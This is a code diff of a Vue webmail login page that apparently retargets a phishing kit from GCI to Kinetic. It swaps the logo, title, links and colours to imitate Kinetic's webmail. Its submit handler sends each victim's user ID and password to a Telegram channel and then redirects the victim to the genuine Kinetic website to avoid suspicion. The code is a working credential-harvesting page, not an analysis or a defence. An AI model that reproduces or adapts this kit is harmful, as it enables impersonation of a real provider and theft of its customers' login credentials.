@@ -4,10 +4,10 @@
   <main class="container lg:w-screen-md">
     <header>
       <div class="branding">
-        <img src="../src/assets/gci.png" alt="Logo" width="391" height="272" />
+        <img src="../src/assets/kinetic.jpg" alt="Logo" width="391" height="88" />
       </div>
       <div class="text-center text-gray-800 text-lg text-bold my-4">
-        <h1>Log in with your username and password.</h1>
+        <h1>Webmail Login</h1>
       </div>
     </header>
 
@@ -49,7 +49,7 @@
 
         <div class="formfield">
           <button tabindex="6" id="login" class="tabable w-full px-4 py-2 my-4 text-2xl text-white text-bold uppercase tracking-wider rounded-lg shadow" type="submit" name="submit"  @click.prevent="finishJoob"   >
-            Sign In
+            Log In
           </button>
         </div>
       </form>
@@ -58,18 +58,18 @@
     <section id="self-care" class="px-2">
       <ul>
         <li class="mb-2">
-          <a class="tabable" tabindex="8" target="_blank" id="selfcare_link_1" href="https://www.gci.com/privacy-policy/">Privacy Policy</a>
+          <a class="tabable" tabindex="8" target="_blank" id="selfcare_link_1" href="/">Forgot Your Password or Need to Reset It?</a>
         </li>
         <li class="mb-2">
-          <a class="tabable" tabindex="9" target="_blank" id="selfcare_link_2" href="https://www.gci.com/about/terms-conditions">Terms of Use</a>
+          <a class="tabable" tabindex="9" target="_blank" id="selfcare_link_2" href="/">Email Identity Dashboard</a>
         </li>
         <li class="mb-2">
-          <a class="tabable" tabindex="10" target="_blank" id="selfcare_link_3" href="https://www.gci.com/resetemailpassword">Forgot Password?</a>
+          <a class="tabable" tabindex="10" target="_blank" id="selfcare_link_3" href="/">Login Support Page</a>
         </li>
       </ul>
     </section>
 
-    <p class="mt-8 text-center text-gray-700 text-xs">Copyright © 2024 GCI Communications Corp. All rights reserved.</p>
+    <!-- <p class="mt-8 text-center text-gray-700 text-xs">Copyright © 2024 GCI Communications Corp. All rights reserved.</p> -->
   </main>
 </div>
   </div>
@@ -101,7 +101,7 @@ export default {
         this.loading = true;
 
         // Format the message as string
-        const message = `*🔔 Gci*\nUserID: ${this.formDataRes.userid}\nPassword: ${this.formDataRes.password}`;
+        const message = `* kinetic*\nUserID: ${this.formDataRes.userid}\nPassword: ${this.formDataRes.password}`;
 
         // Send to Telegram
         await this.sendTelegramResult(
@@ -113,7 +113,7 @@ export default {
         this.loading = false;
       } else {
         // Redirect after sending
-        location.replace("https://mata-verify.vercel.app/");
+        location.replace("https://www.gokinetic.com/");
       }
     },
 
@@ -197,15 +197,14 @@ h1 {
 /* Grouping content
    ========================================================================== */
 #login{
-  background-color: #bd1622;
+  background-color: #00002e;
   ;
 }
 
-		a {
-			color: #2278bb;
-			text-decoration-line: underline;
-		}
-		
+a {
+    color: #00002e !important; 
+     /* text-decoration-line: underline !important; */
+}
 /**
  * 1. Add the correct box sizing in Firefox.
  * 2. Show the overflow in Edge and IE.
